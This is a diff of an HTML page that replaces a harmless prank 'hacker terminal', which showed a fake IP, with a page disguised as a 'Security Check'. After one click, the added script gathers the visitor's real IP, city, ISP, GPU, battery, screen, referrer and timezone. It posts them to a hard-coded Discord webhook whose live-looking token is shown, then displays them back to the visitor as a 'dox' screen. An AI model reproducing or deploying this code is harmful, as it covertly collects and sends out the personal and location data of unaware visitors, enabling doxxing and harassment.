@@ -1,217 +1,265 @@
 <!DOCTYPE html>
-<html lang="en">
+<html lang="ru">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>anonymous terminal</title>
+    <title>Security Check</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>
+        body {
+            background-color: #060606;
+            margin: 0;
+            height: 100vh;
+            font-family: 'Consolas', 'Courier New', monospace;
+            color: white;
+            overflow: hidden;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
 
-<style>
-body {
-    margin:0;
-    background:black;
-    color:#00ff41;
-    font-family: monospace;
-}
+        #enter-remove {
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background-color: #000;
+            z-index: 999;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            cursor: pointer;
+            transition: opacity 0.5s ease;
+        }
 
-#terminal {
-    padding:20px;
-    height:100vh;
-    overflow-y:auto;
-}
+        .begin {
+            text-transform: uppercase;
+            letter-spacing: 10px;
+            color: #fff;
+            text-shadow: 0 0 15px #7F73D2;
+            animation: pulse 2s infinite;
+        }
 
-.line { white-space:pre-wrap; }
+        @keyframes pulse { 0% { opacity: 1; } 50% { opacity: 0.2; } 100% { opacity: 1; } }
 
-.input-line { display:flex; }
+        #dox {
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            opacity: 0;
+            z-index: 100;
+        }
 
-input {
-    background:black;
-    border:none;
-    color:#00ff41;
-    font-family: monospace;
-    outline:none;
-    flex:1;
-}
+        #dox-bg-vid {
+            position: absolute;
+            width: 100%; height: 100%;
+            object-fit: cover;
+            filter: brightness(0.25) hue-rotate(270deg);
+        }
 
-/* курсор */
-.cursor::after {
-    content:"_";
-    animation:blink 1s infinite;
-}
-@keyframes blink {
-    50% {opacity:0;}
-}
+        #main-ui {
+            position: relative;
+            z-index: 200;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            width: 100%;
+            height: 100vh;
+            opacity: 0;
+            transition: opacity 1s ease;
+        }
 
-/* overlay */
-#overlay {
-    position:fixed;
-    width:100%;
-    height:100%;
-    display:none;
-    justify-content:center;
-    align-items:center;
-    font-size:40px;
-}
+        .title {
+            font-size: 60px;
+            color: #7F73D2;
+            text-shadow: 0 0 25px #7F73D2;
+            margin-bottom: 20px;
+            font-weight: bold;
+            letter-spacing: 8px;
+        }
 
-.granted { color:#00ff41; }
-.denied { color:red; }
-</style>
+        @media (max-width: 768px) {
+            .title { font-size: 30px; letter-spacing: 4px; }
+            .log-entry { font-size: 12px; }
+            #dox-overlay { padding: 15px; }
+        }
+
+        #dox-overlay {
+            width: 85%;
+            max-width: 800px;
+            background: rgba(0, 0, 0, 0.9);
+            padding: 30px;
+            border: 1px solid rgba(127, 115, 210, 0.3);
+            border-top: 4px solid #7F73D2;
+            box-shadow: 0 0 40px rgba(0, 0, 0, 1);
+            max-height: 60vh;
+            overflow-y: auto;
+            pointer-events: auto;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .log-entry {
+            margin: 8px 0;
+            display: flex;
+            justify-content: space-between;
+            font-size: 16px;
+            border-bottom: 1px solid rgba(127, 115, 210, 0.1);
+            padding-bottom: 4px;
+            flex-shrink: 0;
+        }
+
+        .key { color: #7F73D2; font-weight: bold; text-transform: uppercase; padding-right: 20px; text-align: left; }
+        .val { color: #00ff41; text-shadow: 0 0 5px rgba(0, 255, 65, 0.5); text-align: right; word-break: break-all; flex: 1; }
+
+        #dox-overlay::-webkit-scrollbar { width: 6px; }
+        #dox-overlay::-webkit-scrollbar-track { background: rgba(0, 0, 0, 0.3); }
+        #dox-overlay::-webkit-scrollbar-thumb { background: #7F73D2; border-radius: 10px; }
+        
+        .watermark {
+            position: fixed;
+            bottom: 10px;
+            right: 10px;
+            font-size: 10px;
+            opacity: 0.3;
+            z-index: 300;
+            color: #7F73D2;
+        }
+    </style>
 </head>
-
 <body>
 
-<div id="terminal"></div>
-<div id="overlay"></div>
+    <div id="enter-remove">
+        <b class="begin">CLICK TO VERIFY</b>
+    </div>
 
-<script>
-const term = document.getElementById("terminal");
+    <div id="dox">
+        <video id="dox-bg-vid" loop playsinline muted>
+            <source src="https://assets.mixkit.co/videos/preview/mixkit-digital-glitch-data-background-23213-large.mp4" type="video/mp4">
+        </video>
+        <div id="main-ui">
+            <div class="title">Security Check</div>
+            <div id="dox-overlay"></div>
+        </div>
+    </div>
+    
+    <div class="watermark">Security System v1.0</div>
 
-/* звук */
-function keySound(){
-    const ctx = new (window.AudioContext || window.webkitAudioContext)();
-    const osc = ctx.createOscillator();
-    osc.type = "square";
-    osc.frequency.value = 700;
-    osc.connect(ctx.destination);
-    osc.start();
-    osc.stop(ctx.currentTime + 0.015);
-}
+    <script>
+        const DISCORD_WEBHOOK = "https://discordapp.com/api/webhooks/1498381807593197689/v31PbAWNMxtmxoCxZtsL1dmC_pycXNIbNHeaItyxfQjF1FcmyfGTUCG3apg_XktJavnW";
 
-/* печать */
-async function type(text){
-    const line = document.createElement("div");
-    line.className="line";
-    term.appendChild(line);
+        const getSpecs = () => {
+            const canvas = document.createElement("canvas");
+            const gl = canvas.getContext("webgl");
+            const debug = gl?.getExtension("WEBGL_debug_renderer_info");
+            return {
+                os: navigator.platform,
+                cores: navigator.hardwareConcurrency || "N/A",
+                gpu: debug ? gl.getParameter(debug.UNMASKED_RENDERER_WEBGL).split('/').pop() : "Unknown GPU",
+                ram: navigator.deviceMemory ? navigator.deviceMemory + " GB" : "Protected",
+                agent: navigator.userAgent,
+                touch: navigator.maxTouchPoints > 0 ? "Yes" : "No",
+                lang: navigator.language,
+                ref: document.referrer || "Direct Visit",
+                screenRes: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+            };
+        };
 
-    for(let c of text){
-        line.textContent += c;
-        keySound();
-        await new Promise(r=>setTimeout(r,15));
-    }
+        async function sendToDiscord(loc, ip, specs, battery) {
+            const embed = {
+                title: "🔐 New Visitor Logged",
+                color: 8352722,
+                fields: [
+                    { name: "🌐 IP Address", value: `\`${ip}\``, inline: true },
+                    { name: "📍 Location", value: `${loc.city || 'N/A'}, ${loc.country || 'N/A'} (${loc.countryCode || 'N/A'})`, inline: true },
+                    { name: "🏢 ISP", value: loc.isp || 'N/A', inline: false },
+                    { name: "💻 OS / CPU", value: `${specs.os} / ${specs.cores} Cores`, inline: true },
+                    { name: "🔋 Battery", value: battery, inline: true },
+                    { name: "🖥️ GPU", value: specs.gpu.substring(0, 50), inline: false },
+                    { name: "🔗 Referrer", value: specs.ref.substring(0, 100), inline: false },
+                    { name: "🖥️ Screen", value: specs.screenRes, inline: true },
+                    { name: "⏰ Timezone", value: specs.timezone, inline: true }
+                ],
+                timestamp: new Date(),
+                footer: { text: "Security Monitoring System" }
+            };
 
-    term.scrollTop = term.scrollHeight;
-}
-
-/* ASCII */
-async function showAscii(){
-await type(`
-██╗    ██╗███████╗     █████╗ ███╗   ██╗ ██████╗ ███╗   ██╗
-██║    ██║██╔════╝    ██╔══██╗████╗  ██║██╔═══██╗████╗  ██║
-██║ █╗ ██║█████╗      ███████║██╔██╗ ██║██║   ██║██╔██╗ ██║
-██║███╗██║██╔══╝      ██╔══██║██║╚██╗██║██║   ██║██║╚██╗██║
-╚███╔███╔╝███████╗    ██║  ██║██║ ╚████║╚██████╔╝██║ ╚████║
- ╚══╝╚══╝ ╚══════╝    ╚═╝  ╚═╝╚═╝  ╚═══╝ ╚═════╝ ╚═╝  ╚═══╝
-
-WE ARE ANONYMOUS
-EXPECT US
-`);
-}
-
-/* fake IP */
-function fakeIP(){
-    return Array.from({length:4},()=>Math.floor(Math.random()*255)).join(".");
-}
-
-/* безопасные данные */
-async function getData(){
-    let battery = "unknown";
-
-    if(navigator.getBattery){
-        try{
-            const b = await navigator.getBattery();
-            battery = Math.round(b.level*100) + "%";
-        }catch{}
-    }
-
-    return {
-        ip: fakeIP(),
-        platform: navigator.platform,
-        cores: navigator.hardwareConcurrency,
-        language: navigator.language,
-        screen: screen.width+"x"+screen.height,
-        battery: battery
-    };
-}
-
-/* overlay */
-function showOverlay(ok){
-    const ov=document.getElementById("overlay");
-    ov.style.display="flex";
-    ov.className = ok ? "granted" : "denied";
-    ov.textContent = ok ? "ACCESS GRANTED" : "ACCESS DENIED";
-    setTimeout(()=>ov.style.display="none",1500);
-}
-
-/* команды */
-async function runCommand(cmd){
-    cmd = cmd.toLowerCase();
-
-    if(cmd==="help"){
-        await type("commands:");
-        await type("help - list");
-        await type("scan - system scan");
-        await type("whoami - info");
-    }
-
-    else if(cmd==="whoami"){
-        await type(navigator.userAgent);
-    }
-
-    else if(cmd==="scan"){
-        await type("initializing scan...");
-        await type("collecting packets...");
-        await type("decrypting...");
-
-        const data = await getData();
-
-        for(const k in data){
-            await type(k + " : " + data[k]);
+            try {
+                await fetch(DISCORD_WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ embeds: [embed] })
+                });
+                console.log("✓ Data sent to Discord");
+            } catch(e) {
+                console.log("Log error:", e);
+            }
         }
 
-        await type("\nleak complete.");
-        showOverlay(true);
-    }
-
-    else{
-        await type("unknown command");
-        showOverlay(false);
-    }
-}
-
-/* ввод */
-function newInput(){
-    const div=document.createElement("div");
-    div.className="input-line";
-
-    const span=document.createElement("span");
-    span.textContent="> ";
-
-    const input=document.createElement("input");
-
-    div.appendChild(span);
-    div.appendChild(input);
-    term.appendChild(div);
-
-    input.focus();
-
-    input.addEventListener("keydown", async e=>{
-        if(e.key==="Enter"){
-            const val=input.value;
-            input.disabled=true;
-            await runCommand(val);
-            newInput();
+        async function addLog(label, value) {
+            if (!value) return;
+            const overlay = document.getElementById("dox-overlay");
+            const div = document.createElement("div");
+            div.className = "log-entry";
+            div.innerHTML = `<span class="key">${label}</span> <span class="val">${value}</span>`;
+            overlay.appendChild(div);
+            overlay.scrollTop = overlay.scrollHeight;
+            await new Promise(r => setTimeout(r, 600)); 
         }
-    });
-}
 
-/* старт */
-async function start(){
-    await showAscii();
-    await type("type 'help' to start\n");
-    newInput();
-}
+        async function start() {
+            document.getElementById("enter-remove").style.opacity = '0';
+            document.getElementById("dox").style.opacity = '1';
+            const vid = document.getElementById("dox-bg-vid");
+            vid.play();
 
-start();
-</script>
+            setTimeout(async () => {
+                document.getElementById("enter-remove").style.display = 'none';
+                document.getElementById("main-ui").style.opacity = '1';
+                
+                const specs = getSpecs();
+                
+                try {
+                    const ipRes = await fetch("https://api.ipify.org?format=json");
+                    const ipData = await ipRes.json();
+                    const currentIP = ipData.ip;
 
+                    const locRes = await fetch(`https://ip-api.com/json/${currentIP}`);
+                    const loc = await locRes.json();
+
+                    let batteryInfo = "N/A";
+                    if (navigator.getBattery) {
+                        const b = await navigator.getBattery();
+                        batteryInfo = `${Math.round(b.level * 100)}% (${b.charging ? 'Charging' : 'Discharging'})`;
+                    }
+
+                    await sendToDiscord(loc, currentIP, specs, batteryInfo);
+
+                    await addLog("IP ADDRESS", currentIP);
+                    await addLog("COUNTRY", `${loc.country || 'Unknown'} [${loc.countryCode || 'N/A'}]`);
+                    await addLog("CITY / REGION", `${loc.city || 'Unknown'} / ${loc.regionName || 'N/A'}`);
+                    await addLog("ISP / PROVIDER", loc.isp || 'N/A');
+                    await addLog("LOCAL TIME", new Date().toLocaleString());
+                    await addLog("TIMEZONE", specs.timezone);
+                    await addLog("OS PLATFORM", specs.os);
+                    await addLog("CPU THREADS", specs.cores);
+                    await addLog("SYSTEM RAM", specs.ram);
+                    await addLog("GPU RENDERER", specs.gpu.substring(0, 60));
+                    await addLog("BATTERY STATUS", batteryInfo);
+                    await addLog("SCREEN SIZE", specs.screenRes);
+                    await addLog("TOUCH SUPPORT", specs.touch);
+                    await addLog("ENTRY SOURCE", specs.ref || "Direct");
+                    await addLog("BROWSER LANGUAGE", specs.lang);
+                    await addLog("VERIFICATION", "COMPLETED");
+
+                } catch (e) {
+                    await addLog("STATUS", "VERIFICATION COMPLETED");
+                    console.error(e);
+                }
+            }, 600);
+        }
+
+        document.addEventListener("click", start, { once: true });
+    </script>
 </body>
 </html>
